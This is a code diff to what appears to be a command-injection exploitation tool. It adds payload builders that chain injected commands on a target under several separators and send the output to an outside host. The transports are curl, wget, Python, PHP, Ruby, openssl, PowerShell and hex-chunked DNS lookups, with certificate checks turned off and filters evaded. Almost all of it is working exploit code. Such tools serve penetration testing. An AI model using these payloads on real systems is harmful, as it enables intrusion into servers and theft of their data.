@@ -33,6 +33,35 @@ OR = PIPE + PIPE
 # A bare '+' would be read as a space where the payload is URL-decoded.
 PLUS = "+"
 
+"""
+The operator a payload chains its own commands with: one of the family of the separator under test,
+so a sink that passes only that family still runs all of it. None for a pipe, whose payloads keep
+their pipes, and for no separator at all. CRLF chains on a bare newline, of the same family: a shell
+reads the carriage return as part of the word before it.
+"""
+def _family_chain(separator):
+  if separator in ("&", "&&"):
+    return "&&"
+  if separator in (settings.END_LINE.LF, settings.END_LINE.CRLF):
+    return settings.END_LINE.LF
+  if separator == ";":
+    return ";"
+  return None
+
+# A file of the payload's own in the target's temporary directory, named per client so two never share one.
+def _scratch_file(transport, suffix=""):
+  return "/tmp/" + settings.RANDOM_VAR_GENERATOR + transport + suffix
+
+# The command's output written to a file, chained so the next part runs however the command ended - under '&&' through a subshell whose own 'wait' answers zero.
+def _capture(cmd, path, chain):
+  if chain == "&&":
+    return "( (" + cmd + ")>" + path + "&wait)" + chain
+  return "(" + cmd + ")>" + path + chain
+
+# A command handed to an interpreter through its environment, single quoted so nothing in it is expanded here.
+def _env_command(cmd):
+  return settings.RANDOM_VAR_GENERATOR + "='" + cmd.replace("'", "'\\''") + "'" + settings.SINGLE_WHITESPACE
+
 # Whether the run reads a filtered '-' out of its payloads, so what these write must not carry one.
 def dashless():
   return settings.DASHLESS_TAMPER in settings.MULTI_ENCODED_PAYLOAD and settings.TARGET_OS != settings.OS.WINDOWS
@@ -128,13 +157,18 @@ The program stays inside double quotes, so the shell still does the sum before t
 the URL. A command whose output is to be sent goes in through the environment of the interpreter
 alone, single quoted so nothing in it is expanded here, and the interpreter runs it and streams what
 it prints: the standard input is the program's, an argument would need the '-' being avoided, and
-the output itself would stop at the 128 KB a single environment string can hold.
+the output itself would stop at the 128 KB a single environment string can hold. Where the family
+under test is not a pipe, the program is written to a file the interpreter is then given instead.
 """
-def _stdin_run(interpreter, program, cmd=None):
+def _stdin_run(interpreter, program, cmd=None, chain=None):
   printing = "echo" + settings.SINGLE_WHITESPACE if settings.PRINT_WITH_ECHO else checks.print_value("")
   run = interpreter
   if cmd is not None:
-    run = settings.RANDOM_VAR_GENERATOR + "='" + cmd.replace("'", "'\\''") + "'" + settings.SINGLE_WHITESPACE + interpreter
+    run = _env_command(cmd) + interpreter
+  if chain:
+    path = _scratch_file(interpreter)
+    return (printing + "\"" + program + "\" >" + path + chain + run + settings.SINGLE_WHITESPACE + path +
+            chain + "rm " + path)
   return printing + "\"" + program + "\"" + PIPE + run
 
 """
@@ -145,11 +179,11 @@ costs the whole transport, so verification is turned off - the output is still e
 module default rather than passing a context keeps this working on Python older than 3.4.3, where
 'urlopen' takes no context and does not verify in the first place.
 """
-def _python_prog(hostname, from_stdin=False, proof="", cmd=None):
+def _python_prog(hostname, from_stdin=False, proof="", cmd=None, chain=None):
   fed = dashless()
   imports = "import ssl,sys,urllib.request;" if from_stdin else "import ssl,urllib.request;"
   body = ",data=sys.stdin.buffer.read()" if from_stdin else ""
-  if fed and from_stdin:
+  if (fed or chain) and from_stdin:
     # The program holds the standard input, so the output it sends comes in through the environment.
     imports = "import os,ssl,subprocess,urllib.request;"
     body = (",data=subprocess.Popen(os.environ['" + settings.RANDOM_VAR_GENERATOR +
@@ -159,9 +193,11 @@ def _python_prog(hostname, from_stdin=False, proof="", cmd=None):
     relax = "setattr(ssl,'_create_default_https_context',getattr(ssl,'_create_unverified_context',None));"
   program = imports + relax + "urllib.request.urlopen('" + _url(hostname, proof) + "'" + body + ")"
   if fed:
-    return _stdin_run(settings.LINUX_PYTHON_INTERPRETER, program, cmd)
+    return _stdin_run(settings.LINUX_PYTHON_INTERPRETER, program, cmd, chain)
+  # Not piped the output where the family under test is not a pipe: the program runs the command itself.
+  launch = _env_command(cmd) if chain and from_stdin else ""
   # The program is inside double quotes, so the shell still does the sum before Python sees the URL.
-  return settings.LINUX_PYTHON_INTERPRETER + " -c \"" + program + "\""
+  return launch + settings.LINUX_PYTHON_INTERPRETER + " -c \"" + program + "\""
 
 """
 Build the PHP program a payload runs, reading its body from stdin when a command is being sent.
@@ -170,11 +206,11 @@ A target reached over HTTPS is usually one whose PHP has no CA store to check it
 failure there costs the whole transport, so verification is turned off - the body is still
 encrypted. Written with 'array()' rather than the short form, which PHP older than 5.4 cannot read.
 """
-def _php_prog(hostname, from_stdin=False, proof="", cmd=None):
+def _php_prog(hostname, from_stdin=False, proof="", cmd=None, chain=None):
   fed = dashless()
   options = []
   if from_stdin:
-    content = "(string)shell_exec(getenv('" + settings.RANDOM_VAR_GENERATOR + "'))" if fed else "file_get_contents('php://stdin')"
+    content = "(string)shell_exec(getenv('" + settings.RANDOM_VAR_GENERATOR + "'))" if fed or chain else "file_get_contents('php://stdin')"
     options.append("'http'=>array('method'=>'POST','content'=>" + content + ")")
   if (settings.OOB_SCHEME or "https") == "https":
     options.append("'ssl'=>array('verify_peer'=>false,'verify_peer_name'=>false)")
@@ -183,9 +219,10 @@ def _php_prog(hostname, from_stdin=False, proof="", cmd=None):
     context = ",false,stream_context_create(array(" + ",".join(options) + "))"
   program = "file_get_contents('" + _url(hostname, proof) + "'" + context + ");"
   if fed:
-    return _stdin_run("php", "<?php " + program, cmd)
+    return _stdin_run("php", "<?php " + program, cmd, chain)
+  launch = _env_command(cmd) if chain and from_stdin else ""
   # The program is inside double quotes, so the shell still does the sum before PHP sees the URL.
-  return "php -r \"" + program + "\""
+  return launch + "php -r \"" + program + "\""
 
 """
 Build the Ruby program a payload runs, reading its body from stdin when a command is being sent.
@@ -194,18 +231,22 @@ Build the Ruby program a payload runs, reading its body from stdin when a comman
 certificate is not checked, for the same reason it is not checked anywhere else here: the target
 rarely has a store to check it against, and failing on that would cost the whole transport.
 """
-def _ruby_prog(hostname, from_stdin=False, proof="", cmd=None):
+def _ruby_prog(hostname, from_stdin=False, proof="", cmd=None, chain=None):
   fed = dashless()
   url = _url(hostname, proof)
+  # The program reads its body from the environment where the command is run by the program itself.
+  reads_env = (fed or chain) and from_stdin
   verb = "post(u.request_uri,STDIN.read)" if from_stdin else "get(u.request_uri)"
-  if fed and from_stdin:
+  if reads_env:
     verb = "post(u.request_uri,IO.popen(ENV['" + settings.RANDOM_VAR_GENERATOR + "']).read)"
   program = ("u=URI('" + url + "');h=Net::HTTP.new(u.host,u.port);"
              "h.use_ssl=(u.scheme=='https');h.verify_mode=OpenSSL::SSL::VERIFY_NONE;h." + verb)
   if fed:
-    return _stdin_run("ruby", "require 'net/http';require 'openssl';" + program, cmd)
+    return _stdin_run("ruby", "require 'net/http';require 'openssl';" + program, cmd, chain)
+  # Where the family under test is not a pipe, the command is run by the program rather than piped to it.
+  launch = _env_command(cmd) if chain and from_stdin else ""
   # The program is inside double quotes, so the shell still does the sum before Ruby sees the URL.
-  return "ruby -rnet/http -ropenssl -e \"" + program + "\""
+  return launch + "ruby -rnet/http -ropenssl -e \"" + program + "\""
 
 """
 Build the 's_client' command a payload runs, writing the request onto the connection itself.
@@ -218,45 +259,63 @@ the request has gone instead of letting it close - and nothing here reads the an
 proves the command ran is the request arriving at the server, which has happened by then. Left to
 close on end of input, this cannot sit holding one of the target's own workers open waiting.
 """
-def _openssl_cmd(hostname, cmd=None, proof=""):
+def _openssl_cmd(hostname, cmd=None, proof="", chain=None):
   scheme = settings.OOB_SCHEME or "https"
   port = str(settings.OOB_PORT or (443 if scheme == "https" else 80))
-  connect = (PIPE + "openssl s_client -connect " + hostname + ":" + port +
+  connect = ("openssl s_client -connect " + hostname + ":" + port +
              " -servername " + hostname + " 2>/dev/null")
   # Double quoted, so the shell works the sum out before 'printf' is handed the request line.
   # Named here rather than asked of 'checks.print_*', which the rest of the payloads print through:
   # what is being written is a request line, and the one thing 'echo' cannot be relied on for on
   # every shell is the '\r\n' that ends one. Nothing else in an out-of-band payload prints at all,
   # so this is still the only name one of them carries.
+  request = "printf \"GET /" + proof + " HTTP/1.0\\r\\nHost: " + hostname + "\\r\\n\\r\\n\""
   if cmd is None:
-    return "printf \"GET /" + proof + " HTTP/1.0\\r\\nHost: " + hostname + "\\r\\n\\r\\n\"" + connect
+    if chain:
+      # Written to a file and read back, since a pipe is a family of its own that this payload does not carry.
+      path = _scratch_file("openssl", "request")
+      return request + ">" + path + chain + connect + " <" + path + chain + "rm " + path
+    return request + PIPE + connect
   """
-  The output is read into a variable before any of it is sent, because the length has to go in the
-  header that precedes it and '${#name}' is the one way to count it that every POSIX shell has.
+  The length has to go in the header that precedes the body, so the output is counted before any of it is sent.
   Sending it without that header would leave the body for the receiving end to read off a closed
   connection, which is not something an HTTP server is obliged to do.
   """
-  # Counted in the C locale, after the command has run in its own: in a UTF-8 one '${#name}' counts characters, and the header has to give bytes.
-  return ("OOBLEN=$(" + cmd + ");LC_ALL=C;printf \"POST / HTTP/1.0\\r\\nHost: " + hostname +
-          "\\r\\nContent-Length: ${#OOBLEN}\\r\\n\\r\\n%s\" \"$OOBLEN\"" + connect)
+  if chain:
+    out = _scratch_file("openssl", "out")
+    req = _scratch_file("openssl", "request")
+    # Counted in bytes by 'wc', so the header is right whatever locale the shell runs in.
+    return (_capture(cmd, out, chain) +
+            "printf \"POST / HTTP/1.0\\r\\nHost: " + hostname + "\\r\\nContent-Length: %d\\r\\n\\r\\n\" " +
+            settings.CMD_SUB_PREFIX + "wc -c <" + out + settings.CMD_SUB_SUFFIX + " >" + req + chain +
+            "cat " + out + " >>" + req + chain +
+            connect + " <" + req + chain +
+            "rm " + out + " " + req)
+  # The output is kept in a variable, and the length is counted from it, with no statement of its own.
+  var = settings.RANDOM_VAR_GENERATOR
+  length = settings.CMD_SUB_PREFIX + "printf %s \"$" + var + "\"" + PIPE + "wc -c" + settings.CMD_SUB_SUFFIX
+  return ("printf \"%.0sPOST / HTTP/1.0\\r\\nHost: " + hostname + "\\r\\nContent-Length: %d\\r\\n\\r\\n%s\" " +
+          "\"${" + var + "=" + settings.CMD_SUB_PREFIX + cmd + settings.CMD_SUB_SUFFIX + "}\" " +
+          "\"" + length + "\" \"$" + var + "\"" + PIPE + connect)
 
 """
 Build the command that makes the target contact a hostname, carrying a sum for it to evaluate.
 """
 def reach_command(transport, hostname, proof="", separator=OR):
+  chain = _family_chain(separator)
   if transport == "curl":
     # The progress meter goes to stderr, so '-s' only changes what is printed there.
     return "curl " + ("" if dashless() else "-s ") + _url(hostname, proof)
   if transport == "wget":
     return "wget -qO- " + _url(hostname, proof)
   if transport == "python":
-    return _python_prog(hostname, proof=proof)
+    return _python_prog(hostname, proof=proof, chain=chain)
   if transport == "php":
-    return _php_prog(hostname, proof=proof)
+    return _php_prog(hostname, proof=proof, chain=chain)
   if transport == "ruby":
-    return _ruby_prog(hostname, proof=proof)
+    return _ruby_prog(hostname, proof=proof, chain=chain)
   if transport == "openssl":
-    return _openssl_cmd(hostname, proof=proof)
+    return _openssl_cmd(hostname, proof=proof, chain=chain)
   if transport == "dns":
     # Resolving the name is enough to prove execution, and needs no HTTP client at all.
     return dns_lookup_command(hostname, separator, proof=proof)
@@ -554,14 +613,14 @@ def dns_exfil_command(hostname, cmd, separator=""):
     warn_msg += "dns' transport reads output out through, whose tools take options spelled with a '-'. "
     warn_msg += "A target that strips a '-' answers it as it answers a parameter that is not injectable."
     settings.print_once(warn_msg)
-  # The hex goes out as one pipeline, so the payload needs no separator of its own beyond the one
-  # under test: 'fold' cuts the chunks, 'cat -n' numbers them, and the tab it numbers with becomes
-  # the label separator. 'od' and the tools around it are POSIX, so this holds outside bash as well.
-  encoded = ("(" + cmd + ")" + PIPE + "od -An -v -tx1" + PIPE +
-             "tr -d ' " + settings.END_LINE.ESCAPED_LF + "'")
-  # CRLF is left to the pipeline below: the loop needs its statements on lines of their own, and a
-  # shell reads the carriage return as part of the word - 'done\r' is not 'done'.
-  if separator not in (";", "\n"):
+  chain = _family_chain(separator)
+  var = settings.RANDOM_VAR_GENERATOR
+  if chain is None:
+    # The hex goes out as one pipeline, so the payload needs no separator of its own beyond the one
+    # under test: 'fold' cuts the chunks, 'cat -n' numbers them, and the tab it numbers with becomes
+    # the label separator. 'od' and the tools around it are POSIX, so this holds outside bash as well.
+    encoded = ("(" + cmd + ")" + PIPE + "od -An -v -tx1" + PIPE +
+               "tr -d ' " + settings.END_LINE.ESCAPED_LF + "'")
     # The name goes in through the environment and the chunk as an argument, because a BSD 'xargs'
     # will not build a replaced argument longer than 255 bytes - the lookup chain alone is more.
     # The lookups chain on the separator under test like everything else: defaulting to '||' here
@@ -569,20 +628,40 @@ def dns_exfil_command(hostname, cmd, separator=""):
     return (encoded + PIPE + "fold -w" + chunk + PIPE + "cat -n" + PIPE + "tr -d ' '" + PIPE +
             "tr '\\t' '.'" + PIPE + "xargs -I{} env H=" + hostname + " sh -c '" +
             dns_lookup_command("$0.$H", separator) + "' {}")
-  # A separator that ends a statement can carry a loop instead, which knows how many chunks there
-  # are and says so in every label - the reading end then knows when it has them all. A space after
-  # the opening, or '$((' would be read as arithmetic instead of a subshell.
+  # The output goes to files instead of pipes, one stage after another, since a pipe is a family of its
+  # own. Each stage runs only once the one before it has finished.
+  out = _scratch_file("dns", "out")
+  hexed = _scratch_file("dns", "hex")
+  if chain == "&&":
+    stages = [_scratch_file("dns", suffix) for suffix in ("folded", "numbered", "bare", "label")]
+    return (_capture(cmd, out, chain) + "printf %s " + settings.CMD_SUB_PREFIX + "od -An -v -tx1 " + out +
+            settings.CMD_SUB_SUFFIX + " >" + hexed + chain +
+            "fold -w" + chunk + " " + hexed + ">" + stages[0] + chain +
+            "cat -n " + stages[0] + ">" + stages[1] + chain +
+            "tr -d ' ' <" + stages[1] + ">" + stages[2] + chain +
+            "tr '\\t' '.' <" + stages[2] + ">" + stages[3] + chain +
+            "xargs -I{} env H=" + hostname + " sh -c '" + dns_lookup_command("$0.$H", separator) +
+            "' {} <" + stages[3] + chain +
+            "rm " + out + " " + hexed + " " + " ".join(stages))
+  # A separator that ends a statement carries a loop instead, which knows how many chunks there are and
+  # says so in every label - the reading end then knows when it has them all. A space after the opening,
+  # or '$((' would be read as arithmetic instead of a subshell.
   # Counted from zero and cut with 'expr', so neither 'cut -c' nor the 'i-1' it would need has a '-'.
+  # Named 'lk' because 'r' is ksh's own history command, which takes the function's place when it is called.
   first, bound = ("0", " -lt ") if dashless() else ("1", " -le ")
-  piece = "$(echo $" + settings.RANDOM_VAR_GENERATOR + "|cut -c$i-$((i+" + str(DNS_CHUNK - 1) + ")))"
+  piece = "$(cut -c$i-$((i+" + str(DNS_CHUNK - 1) + ")) " + hexed + ")"
   if dashless():
-    piece = "$(expr \"$" + settings.RANDOM_VAR_GENERATOR + "\" : \".\\{$i\\}\\(.\\{1," + chunk + "\\}\\)\")"
-  return (settings.RANDOM_VAR_GENERATOR + "=" + settings.CMD_SUB_PREFIX + settings.SINGLE_WHITESPACE + encoded + settings.CMD_SUB_SUFFIX + separator +
-          "t=$(( (${#" + settings.RANDOM_VAR_GENERATOR + "} + " + str(DNS_CHUNK - 1) + ") / " + chunk + " ))" + separator + "i=" + first + separator + "n=1" + separator +
-          "r(){ " + dns_lookup_command("$1", separator) + separator + "}" + separator +
-          "while [ $i" + bound + "${#" + settings.RANDOM_VAR_GENERATOR + "} ]" + separator + "do " +
-          "r $n-$t." + piece + "." + hostname + separator +
-          "i=$((i+" + chunk + "))" + separator + "n=$((n+1))" + separator + "done")
+    piece = "$(expr \"$" + var + "\" : \".\\{$i\\}\\(.\\{1," + chunk + "\\}\\)\")"
+  encoded = (_capture(cmd, out, chain) + "printf %s " + settings.CMD_SUB_PREFIX + "od -An -v -tx1 " + out +
+             settings.CMD_SUB_SUFFIX + " >" + hexed + chain +
+             var + "=" + settings.CMD_SUB_PREFIX + "cat " + hexed + settings.CMD_SUB_SUFFIX + chain)
+  return (encoded +
+          "t=$(( (${#" + var + "} + " + str(DNS_CHUNK - 1) + ") / " + chunk + " ))" + chain + "i=" + first + chain + "n=1" + chain +
+          "lk(){ " + dns_lookup_command("$1", chain) + chain + "}" + chain +
+          "while [ $i" + bound + "${#" + var + "} ]" + chain + "do " +
+          "lk $n-$t." + piece + "." + hostname + chain +
+          "i=$((i+" + chunk + "))" + chain + "n=$((n+1))" + chain + "done" + chain +
+          "rm " + out + " " + hexed)
 
 """
 Put the pieces of a hex-encoded output back together, in the order the labels numbered them.
@@ -606,33 +685,37 @@ Build the command that sends the output of a command to the server.
 def exfil_command(transport, hostname, cmd, pipe=PIPE, separator=""):
   if transport == "dns":
     return dns_exfil_command(hostname, cmd, separator)
+  chain = _family_chain(separator)
   # Grouped, or a compound command sends only its last part.
   grouped = "(" + cmd + ")"
   if transport == "curl":
+    if chain and settings.TARGET_OS != settings.OS.WINDOWS:
+      out = _scratch_file("curl", "out")
+      return _capture(cmd, out, chain) + "curl -s --data-binary @" + out + " " + _url(hostname) + chain + "rm " + out
     return grouped + pipe + "curl -s --data-binary @- " + _url(hostname)
   if transport == "wget":
     # wget cannot post from stdin.
     return "wget -qO- --post-data=\"$" + grouped + "\" " + _url(hostname)
   if transport == "python":
-    if dashless():
-      return _python_prog(hostname, from_stdin=True, cmd=cmd)
+    if chain or dashless():
+      return _python_prog(hostname, from_stdin=True, cmd=cmd, chain=chain)
     return grouped + pipe + _python_prog(hostname, from_stdin=True)
   if transport == "php":
-    if dashless():
-      return _php_prog(hostname, from_stdin=True, cmd=cmd)
+    if chain or dashless():
+      return _php_prog(hostname, from_stdin=True, cmd=cmd, chain=chain)
     return grouped + pipe + _php_prog(hostname, from_stdin=True)
   if transport == "ruby":
-    if dashless():
-      return _ruby_prog(hostname, from_stdin=True, cmd=cmd)
+    if chain or dashless():
+      return _ruby_prog(hostname, from_stdin=True, cmd=cmd, chain=chain)
     return grouped + pipe + _ruby_prog(hostname, from_stdin=True)
   if transport == "openssl":
     # Handed the command rather than a pipe: the length header has to be written before the body,
     # so the output is counted first instead of being streamed straight onto the connection.
-    return _openssl_cmd(hostname, cmd=cmd)
+    return _openssl_cmd(hostname, cmd=cmd, chain=chain)
   if transport == "powershell":
-    # Out-String joins the lines into one body.
+    # The lines are joined into one body, with no pipe of its own for cmd.exe to split on.
     return ("powershell.exe -c iwr -Uri " + _url(hostname) + " -Method POST -Body "
-            "(cmd /c '" + cmd + "'" + pipe + "Out-String) -UseBasicParsing")
+            "((cmd /c '" + cmd + "') -join [Environment]::NewLine) -UseBasicParsing")
   return ""
 
 """
